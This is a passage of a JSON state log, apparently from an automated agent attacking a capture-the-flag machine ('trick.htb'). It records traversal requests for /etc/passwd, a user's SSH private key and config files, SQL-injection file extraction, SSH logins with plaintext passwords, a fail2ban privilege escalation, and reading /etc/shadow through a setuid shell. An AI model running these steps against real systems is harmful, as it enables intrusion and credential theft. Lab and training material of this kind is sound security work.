+          "command": "bash -c 'echo ===TRAVERSAL_ERRORS===; grep -o \"Notice[^<]*\\|Warning[^<]*\\|Fatal[^<]*\" \"/home/kali/ctf/10.129.79.12/payroll/GET__index.php_page_.._.._.._.._.._.._etc_passwd.body\" | head -10; echo ===HOME_DIFF===; grep -o \"Notice[^<]*\\|Warning[^<]*\" \"/home/kali/ctf/10.129.79.12/payroll/GET__index.php_page_home.body\" | head -10; echo ===VIEW_EMP===; cat \"/home/kali/ctf/10.129.79.12/payroll/GET__view_employee.php_id_9.body\" | head -60'"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "bash",
+        "updated_at": "2026-12-12T11:25:46.041803+00:00"
+      },
+      {
+        "command_hash": "880d90841889eb8e3fb674d594a84f67",
+        "created_at": "2026-12-12T11:26:21.390221+00:00",
+        "id": "execution:880d90841889eb8e3fb674d594a84f67",
+        "node_type": "Execution",
+        "params": {
+          "command": "bash -c 'cd /home/kali/ctf/10.129.79.12/payroll && diff <(cat GET__index.php_page_home.body) <(cat \"GET__index.php_page_.._.._.._.._.._.._etc_passwd.body\") | head -40'"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "bash",
+        "updated_at": "2026-12-12T11:26:21.390221+00:00"
+      },
+      {
+        "command_hash": "af7a18f8f824b7acad98ff46a7b3be33",
+        "created_at": "2026-12-12T11:28:26.112079+00:00",
+        "id": "execution:af7a18f8f824b7acad98ff46a7b3be33",
+        "node_type": "Execution",
+        "params": {
+          "command": "python3 /home/kali/ctf/10.129.79.12/probe.py 10.129.79.12 preprod-payroll.trick.htb /home/kali/ctf/10.129.79.12/payroll 140 300 /home/kali/ctf/10.129.79.12/specs6.txt"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "python3",
+        "updated_at": "2026-12-12T11:28:26.112079+00:00"
+      },
+      {
+        "command_hash": "ad47ed41024f84f3da113fc5a8b7ea0b",
+        "created_at": "2026-12-12T11:29:32.068138+00:00",
+        "id": "execution:ad47ed41024f84f3da113fc5a8b7ea0b",
+        "node_type": "Execution",
+        "params": {
+          "command": "python3 /home/kali/ctf/10.129.79.12/probe.py 10.129.79.12 preprod-payroll.trick.htb /home/kali/ctf/10.129.79.12/payroll 140 60 /home/kali/ctf/10.129.79.12/specs7.txt"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "python3",
+        "updated_at": "2026-12-12T11:29:32.068138+00:00"
+      },
+      {
+        "command_hash": "acb341f9c91e68213af6b2deefb56c4e",
+        "created_at": "2026-12-12T11:32:15.583341+00:00",
+        "id": "execution:acb341f9c91e68213af6b2deefb56c4e",
+        "node_type": "Execution",
+        "params": {
+          "command": "python3 /home/kali/ctf/10.129.79.12/probe.py 10.129.79.12 preprod-payroll.trick.htb /home/kali/ctf/10.129.79.12/payroll 140 60 /home/kali/ctf/10.129.79.12/specs8.txt"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "python3",
+        "updated_at": "2026-12-12T11:32:15.583341+00:00"
+      },
+      {
+        "command_hash": "375c5044ca9f2c6c58c2537ad8b6bdfe",
+        "created_at": "2026-12-12T11:37:14.053575+00:00",
+        "id": "execution:375c5044ca9f2c6c58c2537ad8b6bdfe",
+        "node_type": "Execution",
+        "params": {
+          "command": "python3 /home/kali/ctf/10.129.79.12/sqli_extract.py 10.129.79.12 preprod-payroll.trick.htb 2F7661722F7777772F706179726F6C6C2F64625F636F6E6E6563742E706870 --start 1 --len 320 --max-seconds 160 --outfile /home/kali/ctf/10.129.79.12/db_connect.txt"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "python3",
+        "updated_at": "2026-12-12T11:37:14.053575+00:00"
+      },
+      {
+        "command_hash": "edece82584f5e46bdec09e461a31d11f",
+        "created_at": "2026-12-12T11:40:10.958337+00:00",
+        "id": "execution:edece82584f5e46bdec09e461a31d11f",
+        "node_type": "Execution",
+        "params": {
+          "command": "python3 /home/kali/ctf/10.129.79.12/probe.py 10.129.79.12 preprod-payroll.trick.htb /home/kali/ctf/10.129.79.12/payroll 140 60 /home/kali/ctf/10.129.79.12/specs10.txt"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "python3",
+        "updated_at": "2026-12-12T11:40:10.958337+00:00"
+      },
+      {
+        "command_hash": "03a4d309b69b176acd54a7a68fa5a823",
+        "created_at": "2026-12-12T11:40:52.280354+00:00",
+        "id": "execution:03a4d309b69b176acd54a7a68fa5a823",
+        "node_type": "Execution",
+        "params": {
+          "command": "python3 /home/kali/ctf/10.129.79.12/probe.py 10.129.79.12 preprod-payroll.trick.htb /home/kali/ctf/10.129.79.12/payroll 140 60 /home/kali/ctf/10.129.79.12/specs11.txt"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "python3",
+        "updated_at": "2026-12-12T11:40:52.280354+00:00"
+      },
+      {
+        "command_hash": "39c00761e2a20e717659d1421b751f5f",
+        "created_at": "2026-12-12T11:41:36.816376+00:00",
+        "id": "execution:39c00761e2a20e717659d1421b751f5f",
+        "node_type": "Execution",
+        "params": {
+          "command": "python3 /home/kali/ctf/10.129.79.12/probe.py 10.129.79.12 preprod-payroll.trick.htb /home/kali/ctf/10.129.79.12/payroll 140 60 /home/kali/ctf/10.129.79.12/specs12.txt"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "python3",
+        "updated_at": "2026-12-12T11:41:36.816376+00:00"
+      },
+      {
+        "command_hash": "8f85aafe8df312532cb6a11ea9578d39",
+        "created_at": "2026-12-12T11:45:36.028291+00:00",
+        "id": "execution:8f85aafe8df312532cb6a11ea9578d39",
+        "node_type": "Execution",
+        "params": {
+          "command": "python3 /home/kali/ctf/10.129.79.12/nginx_hunt.py"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "python3",
+        "updated_at": "2026-12-12T11:45:36.028291+00:00"
+      },
+      {
+        "command_hash": "c04ad876fe11541d700db83268c26251",
+        "created_at": "2026-12-12T11:48:19.822227+00:00",
+        "id": "execution:c04ad876fe11541d700db83268c26251",
+        "node_type": "Execution",
+        "params": {
+          "command": "python3 /home/kali/ctf/10.129.79.12/grab.py 10.129.79.12 preprod-marketing.trick.htb /home/kali/ctf/10.129.79.12/market 100 / /robots.txt /index.php"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "python3",
+        "updated_at": "2026-12-12T11:48:19.822227+00:00"
+      },
+      {
+        "command_hash": "82a139e147b579afc30dd47eb848e5a9",
+        "created_at": "2026-12-12T11:48:41.802029+00:00",
+        "id": "execution:82a139e147b579afc30dd47eb848e5a9",
+        "node_type": "Execution",
+        "params": {
+          "command": "bash -c \"ssh -V 2>&1; python3 -c 'import paramiko' 2>&1; python3 -c 'import pexpect' 2>&1\""
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "bash",
+        "tool": "bash",
+        "updated_at": "2026-12-12T11:48:41.802029+00:00"
+      },
+      {
+        "command_hash": "6b79a140bb38c501c22de24ee1f4d481",
+        "created_at": "2026-12-12T11:49:31.504777+00:00",
+        "id": "execution:6b79a140bb38c501c22de24ee1f4d481",
+        "node_type": "Execution",
+        "params": {
+          "command": "python3 /home/kali/ctf/10.129.79.12/grab.py 10.129.79.12 preprod-marketing.trick.htb /home/kali/ctf/10.129.79.12/market 100 /index.php?page=services.html /index.php?page=../../../../../../etc/passwd /index.php?page=/etc/passwd /index.php?page=../payroll/index.php"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "python3",
+        "updated_at": "2026-12-12T11:49:31.504777+00:00"
+      },
+      {
+        "command_hash": "aac71e3026bcf93f40bddf70799fa984",
+        "created_at": "2026-12-12T11:49:39.308169+00:00",
+        "id": "execution:aac71e3026bcf93f40bddf70799fa984",
+        "node_type": "Execution",
+        "params": {
+          "command": "python3 /home/kali/ctf/10.129.79.12/ssh_try.py michael TrulyImpossiblePasswordLmao123 SuperGucciRainbowCake"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "python3",
+        "updated_at": "2026-12-12T11:49:39.308169+00:00"
+      },
+      {
+        "command_hash": "47f9f1ca3d480d9de29d77b5dff5e96f",
+        "created_at": "2026-12-12T11:51:56.017539+00:00",
+        "id": "execution:47f9f1ca3d480d9de29d77b5dff5e96f",
+        "node_type": "Execution",
+        "params": {
+          "command": "python3 /home/kali/ctf/10.129.79.12/grab.py 10.129.79.12 preprod-marketing.trick.htb /home/kali/ctf/10.129.79.12/market 100 /index.php?page=about.html /index.php?page=....//....//....//....//....//....//etc/passwd /index.php?page=./services.html /index.php?page=services"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "python3",
+        "updated_at": "2026-12-12T11:51:56.017539+00:00"
+      },
+      {
+        "command_hash": "5034409b8b7cabbd631539b60353bcb0",
+        "created_at": "2026-12-12T11:53:21.970744+00:00",
+        "id": "execution:5034409b8b7cabbd631539b60353bcb0",
+        "node_type": "Execution",
+        "params": {
+          "command": "python3 /home/kali/ctf/10.129.79.12/sqli_extract.py 10.129.79.12 preprod-payroll.trick.htb 2F7661722F7777772F6D61726B65742F696E6465782E706870 --start 1 --len 380 --max-seconds 155 --outfile /home/kali/ctf/10.129.79.12/market_index.txt"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "python3",
+        "updated_at": "2026-12-12T11:53:21.970744+00:00"
+      },
+      {
+        "command_hash": "8b566a8d57db713dae408499c5abe924",
+        "created_at": "2026-12-12T11:55:59.659634+00:00",
+        "id": "execution:8b566a8d57db713dae408499c5abe924",
+        "node_type": "Execution",
+        "params": {
+          "command": "python3 /home/kali/ctf/10.129.79.12/grab.py 10.129.79.12 preprod-marketing.trick.htb /home/kali/ctf/10.129.79.12/market 100 /index.php?page=....//....//....//....//home/michael/.bash_history /index.php?page=....//....//....//....//home/michael/.ssh/id_rsa /index.php?page=....//....//....//....//home/michael/.ssh/authorized_keys /index.php?page=....//....//....//....//var/mail/michael /index.php?page=....//....//....//....//etc/bind/db.trick.htb /index.php?page=....//....//....//....//etc/ssh/sshd_config /index.php?page=....//....//....//....//etc/nginx/sites-enabled/default /index.php?page=....//....//....//....//var/www/payroll/admin_class.php"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "python3",
+        "updated_at": "2026-12-12T11:55:59.659634+00:00"
+      },
+      {
+        "command_hash": "882adcf194dd26dd4d5194d4ca908779",
+        "created_at": "2026-12-12T11:56:57.931505+00:00",
+        "id": "execution:882adcf194dd26dd4d5194d4ca908779",
+        "node_type": "Execution",
+        "params": {
+          "command": "python3 -c \"import shutil,glob; src=glob.glob('/home/kali/ctf/10.129.79.12/market/*id_rsa.body')[0]; shutil.copy(src,'/home/kali/ctf/10.129.79.12/michael_id_rsa'); print(open('/home/kali/ctf/10.129.79.12/michael_id_rsa').read()[:60])\""
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "python3",
+        "updated_at": "2026-12-12T11:56:57.931505+00:00"
+      },
+      {
+        "command_hash": "1bc6b43db65191da5ae0536fd5618a68",
+        "created_at": "2026-12-12T11:57:33.155192+00:00",
+        "id": "execution:1bc6b43db65191da5ae0536fd5618a68",
+        "node_type": "Execution",
+        "params": {
+          "command": "python3 /home/kali/ctf/10.129.79.12/ssh_key.py \"id; hostname; uname -a; ls -la /home/michael; ls -la /home/michael/.ssh 2>&1; sudo -n -l 2>&1 | head -20\""
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "python3",
+        "updated_at": "2026-12-12T11:57:33.155192+00:00"
+      },
+      {
+        "command_hash": "27169c081f26717377c8ec9c48eae16d",
+        "created_at": "2026-12-12T11:59:57.462317+00:00",
+        "id": "execution:27169c081f26717377c8ec9c48eae16d",
+        "node_type": "Execution",
+        "params": {
+          "command": "python3 /home/kali/ctf/10.129.79.12/ssh_key.py \"cat /home/michael/user.txt; echo ---; ls -la /etc/fail2ban/ 2>&1 | head -15; ls -la /etc/fail2ban/action.d/ 2>&1 | head -25; echo ---WRITABLE---; find /etc/fail2ban -writable 2>/dev/null\""
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "python3",
+        "updated_at": "2026-12-12T11:59:57.462317+00:00"
+      },
+      {
+        "command_hash": "9808b6664748214806f6816dfa64f5be",
+        "created_at": "2026-12-12T12:05:00.634692+00:00",
+        "id": "execution:9808b6664748214806f6816dfa64f5be",
+        "node_type": "Execution",
+        "params": {
+          "command": "python3 /home/kali/ctf/10.129.79.12/fail2ban_pwn.py"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "python3",
+        "updated_at": "2026-12-12T12:05:00.634692+00:00"
+      },
+      {
+        "command_hash": "d90e00e28439dad2bbd4c70b21b10f8e",
+        "created_at": "2026-12-12T12:07:50.257017+00:00",
+        "id": "execution:d90e00e28439dad2bbd4c70b21b10f8e",
+        "node_type": "Execution",
+        "params": {
+          "command": "python3 /home/kali/ctf/10.129.79.12/f2b_debug.py"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "python3",
+        "updated_at": "2026-12-12T12:07:50.257017+00:00"
+      },
+      {
+        "command_hash": "f08c1e93839a7400c531bdcc5522d162",
+        "created_at": "2026-12-12T12:08:21.998552+00:00",
+        "id": "execution:f08c1e93839a7400c531bdcc5522d162",
+        "node_type": "Execution",
+        "params": {
+          "command": "python3 /home/kali/ctf/10.129.79.12/ssh_key.py \"cat /etc/fail2ban/jail.d/defaults-debian.conf; echo ---; grep -n 'banaction\\|^action\\|action_mw\\|actionstart' /etc/fail2ban/jail.conf | head -15; echo ---; ls /etc/fail2ban/action.d/ | grep -v '.py' | tail -25\""
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "python3",
+        "updated_at": "2026-12-12T12:08:21.998552+00:00"
+      },
+      {
+        "command_hash": "c9f92bbf21dff5b03b0021fa35f19667",
+        "created_at": "2026-12-12T12:12:15.057113+00:00",
+        "id": "execution:c9f92bbf21dff5b03b0021fa35f19667",
+        "node_type": "Execution",
+        "params": {
+          "command": "python3 /home/kali/ctf/10.129.79.12/f2b_v2.py"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "python3",
+        "updated_at": "2026-12-12T12:12:15.057113+00:00"
+      },
+      {
+        "command_hash": "b2838700a3e235eea660aef3ccab0c65",
+        "created_at": "2026-12-12T12:17:00.932643+00:00",
+        "id": "execution:b2838700a3e235eea660aef3ccab0c65",
+        "node_type": "Execution",
+        "params": {
+          "command": "python3 /home/kali/ctf/10.129.79.12/grab.py 10.129.79.12 preprod-marketing.trick.htb /home/kali/ctf/10.129.79.12/market 100 /index.php?page=....//....//....//....//tmp/.rootbash"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "python3",
+        "updated_at": "2026-12-12T12:17:00.932643+00:00"
+      },
+      {
+        "command_hash": "2c36dbbb7dc0d7e62548d33320668a54",
+        "created_at": "2026-12-12T12:17:21.339027+00:00",
+        "id": "execution:2c36dbbb7dc0d7e62548d33320668a54",
+        "node_type": "Execution",
+        "params": {
+          "command": "python3 /home/kali/ctf/10.129.79.12/ssh_key.py \"/tmp/.rootbash -p -c 'id; echo ---; cat /root/root.txt; echo ---; head -3 /etc/shadow; echo ---; cat /etc/passwd | tail -3'\""
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "python3",
+        "updated_at": "2026-12-12T12:17:21.339027+00:00"
+      },
+      {
+        "command_hash": "b7b3d39a7b3e94945bb29a4a09396d2c",
+        "created_at": "2026-12-12T12:19:41.506506+00:00",
+        "id": "execution:b7b3d39a7b3e94945bb29a4a09396d2c",
+        "node_type": "Execution",
+        "params": {
+          "command": "python3 /home/kali/ctf/10.129.79.12/cleanup_target.py"
+        },
+        "priority": 0.0,
+        "status": "scanned",
+        "target": "10.129.79.12",
+        "tool": "python3",
+        "updated_at": "2026-12-12T12:19:41.506506+00:00"
+      }
+    ]
+  },
+  "saved_at": "2026-12-12T12:19:41.510359+00:00",
+  "version": "2.0"
+}
